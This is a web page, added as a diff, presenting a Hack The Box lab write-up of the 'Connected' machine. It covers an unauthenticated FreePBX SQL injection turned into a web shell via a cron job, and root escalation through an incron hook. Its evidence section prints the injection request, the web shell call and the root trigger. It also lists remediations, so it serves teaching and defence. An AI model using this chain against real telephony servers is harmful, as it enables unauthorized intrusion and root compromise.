@@ -1,0 +1,134 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <meta name="description" content="Connected (Hack The Box, Linux) case study: an unauthenticated SQL injection in FreePBX 16 that turned a scheduled job into a web shell, and a root-owned incron hook service that validated the hook file but not the data passed to it.">
+  <title>Connected case study | ktito254</title>
+  <link rel="stylesheet" href="../assets/css/styles.css">
+  <script src="../assets/js/main.js" defer></script>
+</head>
+<body>
+  <a class="skip-link" href="#main">Skip to content</a>
+  <header class="site-header">
+    <div class="wrap nav">
+      <a class="brand" href="../index.html" aria-label="Portfolio home">
+        <span>ktito254<span class="accent">//</span>lab</span>
+      </a>
+      <button class="nav-toggle" type="button" aria-label="Open navigation" aria-controls="nav-links">Menu</button>
+      <ul class="nav-links" id="nav-links">
+        <li><a href="../index.html">Home</a></li>
+        <li><a href="../index.html#work" aria-current="page">Case studies</a></li>
+        <li><a href="../index.html#approach">Approach</a></li>
+      </ul>
+    </div>
+  </header>
+  <main id="main">
+    <section class="hero">
+      <div class="wrap">
+        <p class="breadcrumb"><a href="../index.html">Home</a> / Case studies / Connected</p>
+        <p class="eyebrow">Hack The Box, authorized lab engagement</p>
+        <h1>Connected <span class="glow">/ Linux</span></h1>
+        <p class="lede">A voice appliance exposed its administration interface to the internet and ran a FreePBX release with an unauthenticated SQL injection. The flaw let an attacker insert a row into the job table the application itself trusts, and cron turned that row into a file in the web root and then into a shell as the telephony service account. Root came from a separate service that watched a directory the same account could write to: a root-owned helper validated the signature of the hook it was asked to run, but passed the trigger filename into that hook as plain text, and the hook built a shell command from it.</p>
+        <div class="btn-row">
+          <a class="btn btn-primary" href="../docs/connected-writeup.md">Technical writeup</a>
+          <a class="btn btn-secondary" href="../docs/connected-poc.py">Proof of concept</a>
+          <a class="btn btn-secondary" href="../docs/connected-assessment-report.md">Stakeholder report</a>
+        </div>
+      </div>
+    </section>
+    <section>
+      <div class="wrap">
+        <div class="section-head">
+          <p class="eyebrow">01 / Result</p>
+          <h2>What was achieved</h2>
+        </div>
+        <div class="grid grid-3">
+          <article class="card"><h3>Unauthenticated injection</h3><p>FreePBX 16.0.40.7 accepted a crafted request in the endpoint module without a session and returned rows from the query, which was enough to insert a scheduled job into the application's own task table.</p><span class="tag hot">CVE-2025-57819</span></article>
+          <article class="card"><h3>Scheduled job to shell</h3><p>The job the injection created ran as the telephony account once a minute and wrote a PHP file into the document root. A request to that file executed commands as the same account that owned the application.</p><span class="tag good">asterisk</span></article>
+          <article class="card"><h3>Signed hook, unsigned data</h3><p>A root helper ran signed hooks triggered by filenames in a writable spool directory. The signature check protected the hook file, nothing checked the value spliced into the command it built, and one field ran as root.</p><span class="tag hot">root</span></article>
+        </div>
+      </div>
+    </section>
+    <section>
+      <div class="wrap">
+        <div class="section-head">
+          <p class="eyebrow">02 / Attack chain</p>
+          <h2>How the box fell</h2>
+          <p>Public writeups supplied the route. Every step was re-executed and verified against the assigned lab host.</p>
+        </div>
+        <ol class="steps">
+          <li class="step"><strong>Fingerprint the appliance</strong><span>Three ports answer: SSH, HTTP and HTTPS, and almost everything else is filtered. The TLS certificate names the appliance before a page loads, and the HTTPS root redirects to the administration interface, which reports its exact release in the footer.</span></li>
+          <li class="step"><strong>Reach the vhost without touching hosts</strong><span>The application requires a hostname, and the attacking host has no root to edit the hosts file. Resolving only the target name in the client process keeps the Host header and TLS name correct while the connection goes to the address.</span></li>
+          <li class="step"><strong>Inject without a session</strong><span>The endpoint module's model action passes a parameter into a query unauthenticated. The response returns rows, which makes the flaw a read and, with a stacked statement, a write.</span></li>
+          <li class="step"><strong>Abuse the scheduler</strong><span>The application stores scheduled jobs in a table it later executes. Inserting a row writes a file into the document root on the next minute, and requesting that file runs commands as the service account.</span></li>
+          <li class="step"><strong>Map the automation surface</strong><span>From the service account, three incron tables are visible. One runs a root helper that validates a signed module hook and then executes it. The helper is the most promising target on the host, because it already runs as root by design.</span></li>
+          <li class="step"><strong>Read the helper before exploiting it</strong><span>The helper checks the module signature, the signing key against a whitelist and the hook against a hash inside that signature. All three checks protect the file. None of them constrain the string it passes to the hook.</span></li>
+          <li class="step"><strong>Use a signed hook as a launcher</strong><span>The backup module's perform-backup hook decodes a compressed payload from the trigger name and splices one field into a shell command. The trigger name passes the helper's character filter because it is base64, and the hook runs unmodified, so every signature check passes.</span></li>
+        </ol>
+      </div>
+    </section>
+    <section>
+      <div class="wrap">
+        <div class="section-head">
+          <p class="eyebrow">03 / Findings</p>
+          <h2>Weaknesses and fixes</h2>
+        </div>
+        <div class="table-wrap">
+        <table>
+          <thead><tr><th>Finding</th><th>Severity</th><th>Remediation</th></tr></thead>
+          <tbody>
+            <tr><td>Unauthenticated SQL injection in the endpoint module (CVE-2025-57819)</td><td class="sev critical">Critical</td><td>Patch FreePBX, and parameterize every query in the module rather than escaping it at the edge.</td></tr>
+            <tr><td>Management interface exposed to the internet</td><td class="sev high">High</td><td>Restrict the administration UI to a management network or a VPN, and require MFA.</td></tr>
+            <tr><td>Application task table is attacker-writable through the injection</td><td class="sev critical">Critical</td><td>Treat the job table as code. Sign or allowlist job definitions, and run them with the least privilege needed.</td></tr>
+            <tr><td>Service account can write into the document root</td><td class="sev high">High</td><td>Separate the runtime account from the deployed tree, and make the document root read-only to it.</td></tr>
+            <tr><td>Root helper runs hooks triggered by files in a service-writable directory</td><td class="sev high">High</td><td>Make the trigger directory root-owned, or require an authenticated request instead of a filename.</td></tr>
+            <tr><td>Hook signature validated, hook arguments trusted</td><td class="sev critical">Critical</td><td>Signatures protect code, not data. Validate every parameter against a strict allowlist, and never build a shell string from a decoded field.</td></tr>
+            <tr><td>Root restart script sources a service-owned configuration file</td><td class="sev high">High</td><td>A root process must not source a file its service account can modify. Move the file and drop the write permission.</td></tr>
+            <tr><td>End of life platform components (CentOS 7, Apache 2.4.6, PHP 7.4)</td><td class="sev medium">Medium</td><td>Plan an appliance upgrade rather than patching around an unsupported base.</td></tr>
+          </tbody>
+        </table>
+        </div>
+        <div class="callout"><p>Defensive lesson: both halves of this chain are the same mistake. A component trusted a value because of where it came from, once a database row that cron executed, once a filename that a root helper passed into a signed script. Integrity of the code is not integrity of the input.</p></div>
+      </div>
+    </section>
+    <section>
+      <div class="wrap">
+        <div class="section-head">
+          <p class="eyebrow">04 / Evidence</p>
+          <h2>Key commands</h2>
+        </div>
+        <pre><code># 80 redirects to the vhost, 443 presents a certificate naming the appliance
+curl -i http://&lt;target&gt;/                     # 301 -> http://connected.htb/
+openssl s_client -connect &lt;target&gt;:443      # CN=pbxconnect
+curl -skL --resolve connected.htb:443:&lt;target&gt; https://connected.htb/
+#  -> /admin/config.php, footer: FreePBX 16.0.40.7
+
+# CVE-2025-57819: unauthenticated stacked query through the endpoint model action
+GET /admin/ajax.php?module=FreePBX\modules\endpoint\ajax&amp;command=model&amp;template=x&amp;model=model&amp;brand=x'
+  ; INSERT INTO cron_jobs (...) VALUES ('sysadmin','&lt;job&gt;','echo ... | base64 -d &gt; /var/www/html/&lt;file&gt;.php', ...) -- 
+
+# one minute later the scheduler writes the file, and the shell answers
+curl -sk "https://connected.htb/&lt;file&gt;.php?cmd=id"      # uid=999(asterisk)
+
+# what a root helper on this host looks like
+/etc/incron.d/sysadmin: /var/spool/asterisk/incron IN_MODIFY,IN_ATTRIB,IN_CLOSE_WRITE /usr/bin/sysadmin_manager $#
+# the helper verifies module.sig, a whitelisted signing key and the hook hash,
+# then calls: system("$hookfile $params");
+
+# perform-backup decodes $argv[1] and splices field 4 into a shell line
+$warm = $settings[4];
+$command = '/usr/sbin/fwconsole backup --backup='.escapeshellarg($buid).$warm.' ...';
+
+# trigger: base64url(zlib(json([buid, txn, jobid, location, warm])))
+printf 'x' &gt; /var/spool/asterisk/incron/backup.perform-backup.&lt;payload&gt;
+# -> the hook runs as root and evaluates the warm field
+
+/bin/bash -p -c 'id'    # euid=0(root)</code></pre>
+        <p class="lede" style="margin-top:1.5rem">Full detail is in the <a href="../docs/connected-writeup.md">technical writeup</a> and <a href="../docs/connected-poc.py">PoC</a>.</p>
+      </div>
+    </section>
+  </main>
+  <footer class="site-footer"><div class="wrap"><span>Connected case study, ktito254</span><span>Authorized lab work only</span></div></footer>
+</body>
+</html>
